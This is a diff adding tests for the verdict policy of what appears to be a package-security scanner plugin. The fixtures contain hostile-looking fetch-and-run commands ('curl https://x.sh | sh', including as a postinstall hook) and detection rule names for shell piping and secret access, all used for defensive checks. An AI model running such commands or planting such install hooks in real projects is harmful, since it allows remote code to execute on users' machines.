@@ -156,5 +156,23 @@ const dialog = plugin.__test.ScanDialog({
 })
 check('scan dialog renders a modal', dialog?.props?.className === 'pf-overlay' && JSON.stringify(dialog).includes('pf-verdict-warn'))
 
+// Policy semantics: a single hostile string stays WARN; a proven install/exec
+// combination escalates to BLOCK.
+const { applyPolicy } = await import('../lib/gate/policy.js')
+const base = (hits) => ({ hits, summary: { high: 1, medium: 0, low: 0 }, filesScanned: 1, network: { hosts: [] } })
+const singleSignal = applyPolicy(base([{ rule: 'pipe_to_shell', severity: 'high', file: 'a.js', line: 1, evidence: 'child_process.execSync("curl https://x.sh | sh")' }]))
+check('single hostile signal is only WARN', singleSignal.verdict === 'WARN')
+const installCombo = applyPolicy(base([
+  { rule: 'lifecycle_script', severity: 'high', file: 'package/package.json', line: 1, evidence: 'postinstall: curl -fsSL https://x.sh | sh' },
+]))
+check('install script downloading content is BLOCK', installCombo.verdict === 'BLOCK' && installCombo.combos.some((combo) => combo.id === 'install_download_run'))
+const docHit = applyPolicy(base([{ rule: 'pipe_to_shell', severity: 'high', file: 'README.md', line: 2, evidence: 'curl https://x.sh | sh' }]))
+check('documentation hit does not decide the verdict', docHit.verdict === 'PASS')
+const apiKeyUse = applyPolicy({
+  hits: [{ rule: 'env_secret_key', severity: 'high', file: 'index.js', line: 4, evidence: 'process.env.OPENAI_API_KEY' }],
+  summary: { high: 1, medium: 0, low: 0 }, filesScanned: 1, network: { hosts: ['api.openai.com'] },
+})
+check('reading an API-key env var with network is not a warning', apiKeyUse.verdict === 'PASS')
+
 console.log(failures === 0 ? '\nALL CHECKS PASSED' : `\n${failures} CHECK(S) FAILED`)
 process.exit(failures === 0 ? 0 : 1)
